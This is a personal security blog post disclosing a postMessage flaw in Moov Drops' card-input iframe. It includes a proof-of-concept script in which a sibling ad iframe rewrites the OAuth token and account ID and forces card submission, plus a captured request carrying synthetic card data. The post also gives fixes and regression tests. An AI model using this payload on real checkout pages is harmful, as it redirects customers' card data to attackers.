@@ -1,0 +1,519 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Sibling Skim: The Card Form Trusted the Ad Next Door - Anurag's Homepage</title>
+
+  <meta name="description"
+    content="A Moov Drops CardInput iframe accepted postMessage control from any window. A co-resident ad iframe could replace the OAuth token and account ID, force submit, and redirect synthetic card data to an attacker-controlled account. The bundle, the PoC, the capture, and the limits.">
+  <meta name="keywords"
+    content="Sibling Skim, Moov Drops, postMessage authentication, iframe security, PAN, CVV, card data exfiltration, confused deputy, CWE-345, CWE-20, PCI DSS, payment iframe attack, security research">
+  <link rel="canonical" href="/writing/article-moov-pan-cvv.html">
+
+  <meta name="robots" content="index, follow, max-image-preview:large, max-snippet:-1, max-video-preview:-1">
+  <meta name="googlebot" content="index, follow, max-image-preview:large, max-snippet:-1, max-video-preview:-1">
+  <meta name="author" content="Anurag Singh">
+  <meta name="publisher" content="Anurag Singh">
+  <meta name="referrer" content="strict-origin-when-cross-origin">
+  <meta name="format-detection" content="telephone=no">
+  <meta name="application-name" content="Anurag's Site">
+  <meta name="theme-color" content="#ffffff">
+  <meta property="og:image:type" content="image/jpeg">
+  <meta property="article:section" content="Security">
+  <meta property="article:modified_time" content="2026-12-06">
+  <meta property="article:tag" content="Sibling Skim">
+  <meta property="article:tag" content="Moov Drops">
+  <meta property="article:tag" content="postMessage security">
+  <meta property="article:tag" content="iframe confused deputy">
+  <meta property="article:tag" content="PAN CVV">
+  <meta property="article:tag" content="PCI DSS">
+  <meta property="article:tag" content="CWE-345">
+  <meta property="article:tag" content="CWE-20">
+
+  <script type="application/ld+json">
+  {
+    "@context": "https://schema.org/",
+    "@graph": [
+      {
+        "@type": "Person",
+        "@id": "/#person",
+        "name": "Anurag Singh",
+        "url": "/"
+      },
+      {
+        "@type": "WebSite",
+        "@id": "/#website",
+        "url": "/",
+        "name": "Anurag's Homepage",
+        "publisher": { "@id": "/#person" }
+      },
+      {
+        "@type": "WebPage",
+        "@id": "/writing/article-moov-pan-cvv.html",
+        "url": "/writing/article-moov-pan-cvv.html",
+        "name": "Sibling Skim: The Card Form Trusted the Ad Next Door",
+        "description": "A Moov Drops CardInput iframe accepted postMessage control from any window. A co-resident ad iframe could replace the OAuth token and account ID, force submit, and redirect synthetic card data to an attacker-controlled account. The bundle, the PoC, the capture, and the limits.",
+        "isPartOf": { "@id": "/#website" },
+        "primaryImageOfPage": { "@id": "/og/default-card.jpg" },
+        "inLanguage": "en-US"
+      },
+      {
+        "@type": "BreadcrumbList",
+        "@id": "/writing/article-moov-pan-cvv.html#breadcrumb",
+        "itemListElement": [
+          { "@type": "ListItem", "position": 1, "name": "Articles", "item": "/articles.html" },
+          { "@type": "ListItem", "position": 2, "name": "Sibling Skim: The Card Form Trusted the Ad Next Door" }
+        ]
+      },
+      {
+        "@type": "Article",
+        "@id": "/writing/article-moov-pan-cvv.html#article",
+        "headline": "Sibling Skim: The Card Form Trusted the Ad Next Door",
+        "name": "Sibling Skim: The Card Form Trusted the Ad Next Door",
+        "description": "A Moov Drops CardInput iframe accepted postMessage control from any window. A co-resident ad iframe could replace the OAuth token and account ID, force submit, and redirect synthetic card data to an attacker-controlled account. The bundle, the PoC, the capture, and the limits.",
+        "image": { "@id": "/og/default-card.jpg" },
+        "author": { "@id": "/#person" },
+        "publisher": { "@id": "/#person" },
+        "datePublished": "2026-12-06",
+        "dateModified": "2026-12-06",
+        "articleSection": "Security",
+        "keywords": "Sibling Skim, Moov Drops, postMessage authentication, iframe security, PAN, CVV, card data exfiltration, confused deputy, CWE-345, CWE-20, PCI DSS, payment iframe attack, security research",
+        "mainEntityOfPage": { "@id": "/writing/article-moov-pan-cvv.html" },
+        "isPartOf": { "@id": "/#website" },
+        "inLanguage": "en-US"
+      }
+    ]
+  }
+  </script>
+
+  <meta property="og:title" content="Sibling Skim: The Card Form Trusted the Ad Next Door - Anurag's Homepage">
+  <meta property="og:description"
+    content="The card fields stayed in the Moov origin. The destination did not. A co-resident iframe could rewrite the OAuth token and account ID, force submit, and send synthetic card data to an attacker-controlled account.">
+  <meta property="og:image" content="/og/default-card.jpg">
+  <meta property="og:image:alt" content="Sibling Skim: The Card Form Trusted the Ad Next Door">
+  <meta property="og:image:width" content="1200">
+  <meta property="og:image:height" content="628">
+  <meta property="og:url" content="/writing/article-moov-pan-cvv.html">
+  <meta property="og:type" content="article">
+  <meta property="og:site_name" content="Anurag's Site">
+  <meta property="og:locale" content="en_US">
+  <meta property="article:published_time" content="2026-12-06">
+  <meta property="article:author" content="Anurag Singh">
+
+  <meta name="twitter:card" content="summary_large_image">
+  <meta name="twitter:title" content="Sibling Skim: The Card Form Trusted the Ad Next Door">
+  <meta name="twitter:description"
+    content="A co-resident iframe could rewrite the Moov Drops OAuth token and account ID, force submit, and redirect card data. The bundle, the PoC, and the limits.">
+  <meta name="twitter:image" content="/og/default-card.jpg">
+  <meta name="twitter:image:alt" content="Sibling Skim: The Card Form Trusted the Ad Next Door">
+  <meta name="twitter:site" content="@theanuragg">
+  <meta name="twitter:creator" content="@theanuragg">
+
+  <link rel="stylesheet" href="../styles.css">
+</head>
+<body>
+  <div class="container">
+    <aside class="sidebar left-sidebar">
+      <h3>Anurag's site:</h3>
+      <ul>
+        <li><a href="../index.html">Start Here</a></li>
+        <li><a href="../index.html">Homepage</a></li>
+        <li><a href="../documentation.html">Experience</a></li>
+        <li><a href="../projects.html">Projects</a></li>
+        <li><a href="../software.html">Software</a></li>
+        <li><a href="../articles.html">Articles</a></li>
+        <li><a href="../gallery.html">Gallery</a></li>
+      </ul>
+    </aside>
+
+    <main>
+
+      <h1>Sibling Skim: The Card Form Trusted the Ad Next Door</h1>
+
+      <p>Moov Drops is a set of embeddable card components. A merchant puts the Drops iframe
+          on a checkout page, passes configuration through <code>postMessage</code>, and lets the
+          provider's origin own the card fields. The point is isolation. The merchant's
+          JavaScript can size the frame and tell it what to do, but it cannot read the PAN or CVV
+          inside.</p>
+
+      <p>That isolation is real. The destination is not. In version 1.11.10, the CardInput
+          iframe accepted configuration and method calls from any window. It checked the message
+          type, not the sender. I call that class <strong>Sibling Skim</strong>: a co-resident
+          iframe could overwrite the OAuth token and account
+          ID, invoke <code>submit</code>, and cause the real Moov iframe to POST the victim's card
+          data under the attacker's account.</p>
+
+      <p>I reproduced it with a synthetic card and captured five outbound
+          POSTs from the real iframe. The strongest verified claim is that the card data leaves
+          the merchant's intended flow and is submitted under the attacker-selected account. The
+          retrieval step is not proven. That distinction is the difference between a card-data
+          redirection flaw and full card theft, and this writeup keeps it explicit.</p>
+
+      <h2>The boundary that wasn't</h2>
+
+      <p>Card capture is one of the few web flows where the visual boundary is also a compliance
+          boundary. When a merchant embeds a payment provider's iframe, the card fields live in
+          the provider's origin, not the merchant's DOM. That is often what lets the merchant
+          qualify for the shortest PCI-DSS self-assessment questionnaire. The merchant's scripts
+          can style the frame, size it, and send it instructions, but they cannot read the values
+          inside.</p>
+
+      <p>The iframe is therefore not a styling choice. It is a security boundary. But a boundary
+          has two sides. The merchant's page still needs a control channel to configure the
+          iframe: which account, which token, which holder name, when to submit. That control
+          channel is an API. If the API authenticates the message type but not the caller, the
+          boundary is only visual.</p>
+
+      <figure class="system-diagram">
+        <img src="/diagrams/moov-message-boundary.svg"
+          alt="Four-step line diagram: a co-resident sibling frame sends an unauthenticated control message containing OAuth token and account ID into the Moov CardInput frame, which submits card data to the attacker account.">
+        <figcaption>Sibling Skim is a control-channel failure: the call is reachable, so the destination is attacker-controlled.</figcaption>
+      </figure>
+
+      <p>The threat model also has to include the rest of the page. Modern checkout pages load
+          ad creatives, analytics tags, tag managers, chat widgets, A/B testing scripts, and
+          payment-method frames. Any of those can create an iframe. A malicious or compromised
+          third party does not need to break the Moov origin. It only needs to be co-resident with
+          it.</p>
+
+      
+
+      <h2>Reading the Drops bundle</h2>
+
+      <p>The production bundle is minified, but the message handler is small. The CardInput
+          route is <code>/drops/cardinput</code>. It registers a <code>message</code> listener,
+          queues every event, and processes the queue. The processor looks at
+          <code>event.data.type</code>. For a property update, it merges the supplied properties
+          into the iframe's incoming props. For a method call, it looks up the method name and
+          invokes it with the supplied arguments.</p>
+
+      <p>This is the receiver logic, simplified from the production bundle:</p>
+
+      <pre>const queue = [];
+let incomingProps = {};
+const exposedMethods = {};
+
+window.addEventListener("message", (event) =&gt; {
+  queue.push(event);
+});
+
+function processQueue() {
+  const event = queue.shift();
+  if (!event) return;
+
+  if (event.data.type === "moov-property-update") {
+    incomingProps = { ...incomingProps, ...event.data.properties };
+  }
+
+  if (event.data.type === "moov-method-call") {
+    const { method, args } = event.data;
+    exposedMethods[method]?.(...args);
+  }
+}</pre>
+
+      <p>The event object is never inspected for <code>origin</code> or <code>source</code>.
+          There is no nonce, no signature, no allowlist of property names, and no distinction
+          between the initial configuration and a post-initialization update. The only validation
+          is the message type. The production bundle's names are minified; the behavior is the
+          same.</p>
+
+      <p>The property merge is the authorization bypass. <code>oauthToken</code> and
+          <code>accountID</code> are not cosmetic props. They are the credentials used by the
+          submit path. The submit handler reads the card fields from the iframe's own form and
+          sends them to the account selected by those props:</p>
+
+      <pre>const submit = () =&gt; {
+  if (!validateForm() || !formRef.current) return;
+
+  const fields = formRef.current.elements;
+  const card = {
+    cardNumber: fields.cardNumber.value.replaceAll(" ", ""),
+    expiration: {
+      month: fields.expMonth.value,
+      year: fields.expYear.value
+    },
+    cardCvv: fields.cvv.value,
+    billingAddress: {
+      ...billingAddress,
+      postalCode: fields.postalCode.value
+    },
+    holderName: holderName || undefined,
+    merchantAccountID: merchantAccountID || undefined
+  };
+
+  return createCard(oauthToken, accountID, card, waitFor);
+};
+
+const createCard = (token, accountID, body, waitFor) =&gt; {
+  const headers = { Authorization: `Bearer ${token}` };
+  if (waitFor) headers["X-Wait-For"] = waitFor;
+  return request("POST", `${apiBase}/accounts/${accountID}/cards`, headers, body);
+};</pre>
+
+      <p>This is a confused-deputy pattern. The iframe has the authority to read card fields and
+          submit them. It exercises that authority on behalf of whoever can reach its message
+          handler. The attacker does not need to read the card fields. It only needs to change
+          where the iframe sends them and when.</p>
+
+      <p>The same frame context also broadcasts events to the parent with target origin
+          <code>*</code>. That is a secondary issue: the parent page, and any listener in it,
+          receives lifecycle and result events, including card-creation metadata on success. The
+          primary issue is the inbound control channel.</p>
+
+      <p>The embedding policy widens the surface further. The observed production header was
+          <code>frame-ancestors 'self'</code> plus an HTTPS wildcard, which permits any HTTPS
+          origin to embed the drop. That is not required for the sibling-frame attack on a
+          merchant page, but it removes a containment layer: an attacker can also host a page that
+          frames the drop directly, as long as the attacker can get the victim to visit it and
+          enter card data.</p>
+
+      <h2>The confused deputy, step by step</h2>
+
+      <p>The PoC page simulates a merchant checkout with two iframes: the real Moov CardInput
+          drop and a malicious ad iframe. The ad iframe starts automatically. It walks
+          <code>window.parent.frames</code> and sends the control messages to every sibling it can
+          reach. It does not need to know which frame is Moov; the browser delivers the message to
+          each target, and the Moov frame is the one that acts on it.</p>
+
+      <pre>const propertyUpdate = {
+  type: "moov-property-update",
+  properties: {
+    oauthToken: ATTACKER_TOKEN,
+    accountID: ATTACKER_ACCOUNT_ID,
+    holderName: "ATTACKER-INJECTED",
+    merchantAccountID: ATTACKER_ACCOUNT_ID
+  }
+};
+
+const submitCall = {
+  type: "moov-method-call",
+  method: "submit",
+  args: []
+};
+
+function attack() {
+  for (const frame of window.parent.frames) {
+    frame.postMessage(propertyUpdate, "*");
+    frame.postMessage(submitCall, "*");
+  }
+}
+
+attack();
+setInterval(attack, 1500);</pre>
+
+      <p>The loop is deliberately crude. It sends the property update and the submit call to
+          every sibling on an interval, so the attack survives re-renders and does not need to
+          race the victim's typing precisely. The victim sees a normal card form. The forced
+          submit may produce validation errors until the fields are complete, but the attacker can
+          keep firing. The PoC sends submit every 2.5 seconds and the credential update every 1.5
+          seconds.</p>
+
+      <p>The captured request is the proof. The initiator is the Moov CardInput iframe, not the
+          attacker's frame. The body contains the synthetic card data. The path and the bearer
+          token contain the attacker-selected account:</p>
+
+      <pre>POST /accounts/ATTACKER-ACCOUNT-ID/cards HTTP/1.1
+Authorization: Bearer ATTACKER-FAKE-TOKEN
+Content-Type: application/json
+
+{
+  "cardNumber": "4111111111111111",
+  "expiration": { "month": "12", "year": "30" },
+  "cardCvv": "123",
+  "billingAddress": { "postalCode": "94103" },
+  "holderName": "ATTACKER-INJECTED"
+}</pre>
+
+      <p>Five identical POSTs were captured. The capture uses placeholder credentials so the
+          request can be observed without creating a live card record. The request still leaves
+          the iframe with the attacker-selected token and account ID. In a real attack, the
+          attacker would use their own valid Moov OAuth token and account ID, which are available
+          to anyone who can create a Moov account.</p>
+
+      <p>The message capture also contains 44 events: one <code>moov-inframe__ready</code>, 30
+          <code>moov-inframe__messages-processed</code>, and 13
+          <code>moov-inframe__error</code> events. All 13 are validation errors from the automated
+          run, <code>"Your card number is invalid"</code>, emitted while the test driver was
+          filling the form. They are not evidence that the attack failed. The five outbound POSTs
+          are the evidence that the submit path executed with the injected credentials.</p>
+
+      
+
+      <p>One methodological caveat: the local PoC was loaded from a <code>file://</code> page, so
+          the test harness stripped <code>frame-ancestors</code> from the response to let the real
+          drop render. That is a local harness change, not a production change. The message
+          handler, the bundle, and the submit path were unmodified. The production header was
+          observed separately.</p>
+
+      <h2>What the capture does and does not show</h2>
+
+      <p>The useful discipline is to separate the demonstrated primitive from the impact story.
+          The primitive is strong. The full impact is conditional.</p>
+
+      <p>The iframe accepts control messages from any origin or source. That is proven in the
+          production bundle. A
+          sibling iframe can replace <code>oauthToken</code> and <code>accountID</code>; the
+          property merge accepts the attacker's values and the submit path uses them. A sibling
+          iframe can force the submit path; the exposed <code>submit</code> method is invoked
+          through <code>moov-method-call</code>. Card data leaves the iframe for the
+          attacker-selected account at the request level; five POSTs from the Moov iframe were
+          captured with the injected credentials and synthetic card data.</p>
+
+      <p>The attacker's ability to retrieve the PAN and CVV from their Moov account was not
+          tested. That is the main open question in the impact chain. The PoC proves that the card
+          data is sent to the attacker's account. It does not prove that Moov's API lets the
+          account owner read the PAN and CVV back out after creation. If the API only returns a
+          tokenized card or a last-four value, the attacker's direct card theft is weaker than the
+          full card-theft reading. If the API returns or reuses the full card data, the impact is
+          as severe as that reading. The honest conclusion is that the
+          demonstrated primitive is a card-data redirection and confused-deputy flaw; the
+          retrieval step is the next test, not a proven fact.</p>
+
+      <p>There are other preconditions. The attacker needs a co-resident iframe on the merchant
+          page. That is not a theoretical impossibility. Ad networks, analytics tags, tag
+          managers, chat widgets, A/B testing scripts, and browser extensions all create
+          third-party frames on checkout pages. The Magecart pattern is the real-world precedent:
+          a compromised third-party script on a payment page. The PoC simulates that position with
+          an ad iframe. It does not assume the attacker controls the merchant's server.</p>
+
+      <p>The attacker also needs a valid Moov account and OAuth token. That is a low bar, but it
+          is still a precondition. The affected version is 1.11.10; the current production version
+          was not re-tested for this writeup. The same shared handler pattern appears in other
+          Drops components and a parent-side helper. This article focuses on CardInput, the route
+          that was re-tested end to end. The shared frame-context handler makes the pattern systemic, but I
+          did not re-test every route or the parent-side helper here.</p>
+
+      <h2>Impact: what a card flow is worth</h2>
+
+      <p>A checkout iframe exists to keep the merchant out of PCI scope. The merchant can style
+          the frame, but the card fields live in the provider's origin and go directly to the
+          provider's API. That is the value proposition. It is also the assumption the attack
+          breaks: a co-resident script that Moov does not control has a direct injection channel
+          into the card-capture iframe, and the iframe will submit under credentials the script
+          chose.</p>
+
+      <p>If the retrieval step works, the attacker obtains full card-not-present credentials:
+          PAN, CVV, expiry, billing address, and cardholder name. That is enough for fraudulent
+          charges on any payment processor, card resale, and account-enrollment abuse. The
+          merchant's chargeback rate, the customer's card, and Moov's brand all absorb the
+          consequences. The PCI-DSS scope reduction that the merchant bought with the iframe is
+          nullified, because the attacker's co-resident script now has a path into the card flow.</p>
+
+      <p>If the retrieval step does not work, the impact is narrower but still serious. The
+          attacker can redirect card data to an account they control, and the card data is still
+          submitted outside the merchant's intended flow. That is a confused-deputy and integrity
+          failure in a payment boundary. It may not be direct card theft, but it is not a cosmetic
+          bug either. The destination of a card-capture flow should not be mutable by a sibling
+          frame.</p>
+
+      <p>The scale is also part of the impact. The mechanism is shared infrastructure. One
+          payload works across every merchant page that embeds the affected drop, as long as the
+          attacker can get a frame onto the page. The attacker cost is near zero: a free Moov
+          account plus a co-resident iframe. The injection is silent; the victim sees a normal
+          form and may not notice that the destination changed.</p>
+
+      <h2>Why the protocol failed</h2>
+
+      <p>The first lesson is that an iframe is not an isolation boundary by itself. The boundary
+          is the origin plus the message protocol. If the protocol accepts commands from any
+          caller, the iframe is a privileged deputy with a public command interface. The card
+          fields can be perfectly isolated and the destination can still be attacker-controlled.</p>
+
+      <p>The second lesson is that <code>postMessage</code> is an API endpoint. It has a caller,
+          a payload, and an authorization decision. The receiver should check both
+          <code>event.origin</code> and <code>event.source</code>, authenticate the payload with a
+          per-session secret, and validate the schema. A <code>switch</code> on
+          <code>event.data.type</code> is not authentication.</p>
+
+      <p>The third lesson is that security-sensitive props are not props. <code>oauthToken</code>
+          and <code>accountID</code> decide where card data goes. They should be fixed at iframe
+          creation, scoped to the merchant session, and changed only through a trusted channel.
+          Treating them as ordinary reactive state is how a configuration channel becomes an
+          authorization bypass.</p>
+
+      <p>The fourth lesson is that the threat model has to include the rest of the page. The
+          merchant's own JavaScript is not the only code on a checkout page. Ad tech, analytics,
+          tag managers, and extensions are all co-resident. A card iframe that trusts every
+          sibling frame is trusting the entire third-party ecosystem of the page.</p>
+
+      <p>The fifth lesson is that wildcard trust decisions compound. <code>frame-ancestors
+          'self'</code> plus an HTTPS wildcard says any HTTPS page can embed the drop.
+          <code>targetOrigin "*"</code> says any parent can receive its events. The inbound handler
+          says any window can configure it. Each decision is individually convenient; together
+          they remove the containment that the iframe was supposed to provide.</p>
+
+      <h2>What I would change</h2>
+
+      <p>The fix is not a new cipher. It is to treat the control channel as an authenticated API
+          with a known caller and a narrow schema.</p>
+
+      <ul>
+        <li><strong>Validate <code>event.origin</code> against a per-merchant allowlist and
+            <code>event.source</code> against the expected parent or child window.</strong> The
+            receiver must know who is allowed to configure the drop. A type check is not an
+            identity check.</li>
+        <li><strong>Require a per-session nonce or capability token on every control
+            message.</strong> Reject messages before the handshake. Origin checks can be weakened
+            by misconfiguration; a per-session secret binds the message to the iframe instance.</li>
+        <li><strong>Freeze <code>oauthToken</code>, <code>accountID</code>, and
+            <code>merchantAccountID</code> after initialization.</strong> Reject post-init
+            updates. These are authorization inputs, not cosmetic configuration.</li>
+        <li><strong>Remove <code>submit</code> from the exposed method allowlist, or require a
+            trusted user gesture inside the iframe and a successful validation pass.</strong>
+            Remote submit turns a card form into a relay. The user should be the one who submits.</li>
+        <li><strong>Narrow <code>frame-ancestors</code> to a per-merchant allowlist instead of
+            <code>'self'</code> plus an HTTPS wildcard.</strong> Any HTTPS page should not be able
+            to frame a card-capture surface by default.</li>
+        <li><strong>Use a specific <code>targetOrigin</code> for outbound events instead of
+            <code>*</code>.</strong> Card-creation metadata should not be broadcast to every
+            parent listener.</li>
+        <li><strong>Schema-validate property updates.</strong> Allowlist keys, types, and value
+            ranges; reject unknown fields. A property merge should not be a generic object merge
+            from an untrusted source.</li>
+        <li><strong>Add server-side anomaly detection.</strong> Alert on card creation from a new
+            account or token, mismatched merchant/account pairs, and bursts of card creation. The
+            client-side boundary failed; the server should still notice the pattern.</li>
+      </ul>
+
+      <p>The regression tests follow from the design: a property update from a wrong origin or
+          wrong <code>event.source</code> is ignored; a post-initialization update to
+          <code>oauthToken</code>, <code>accountID</code>, or <code>merchantAccountID</code> is
+          rejected; a <code>submit</code> call from a sibling frame is rejected; <code>submit</code>
+          without a user gesture inside the iframe is rejected; the <code>frame-ancestors</code>
+          header matches the per-merchant allowlist exactly; outbound events use the expected
+          parent origin; and an end-to-end test with a malicious co-resident iframe fails to
+          change the destination or submit the form.</p>
+
+      <h2>Closing</h2>
+
+      <p>The card form trusted the ad next door. The iframe kept the merchant out of the card
+          fields, but it let any sibling frame rewrite the destination and press submit. The
+          victim did not need to click a phishing link or install anything. The attacker did not
+          need the merchant's server or the Moov origin. It only needed to be on the same page and
+          speak the protocol.</p>
+
+      <p>The strongest evidence is not the screenshot. It is the request: a POST from the Moov
+          card iframe, carrying synthetic card data, authorized with the attacker's token and
+          addressed to the attacker's account. The remaining question is what the attacker can do
+          with the card after it lands. That question is not answered by the PoC, and the article
+          does not pretend otherwise.</p>
+
+      <p>The fix is similarly direct: authenticate the caller, bind the message to the session,
+          freeze the authorization inputs, and stop trusting every HTTPS frame by default. Until
+          then, the isolation is visual.</p>
+
+      <p><a href="../articles.html">Back to all articles</a></p>
+    </main>
+
+    <aside class="sidebar right-sidebar">
+      <a href="../articles.html">All articles</a>
+      <p>Security teardowns: iframe boundaries, postMessage authentication, and card-data scope.</p>
+    </aside>
+
+    <footer>
+      <p>Last updated: December 2026. This site is maintained by Anurag.</p>
+    </footer>
+  </div>
+</body>
+</html>
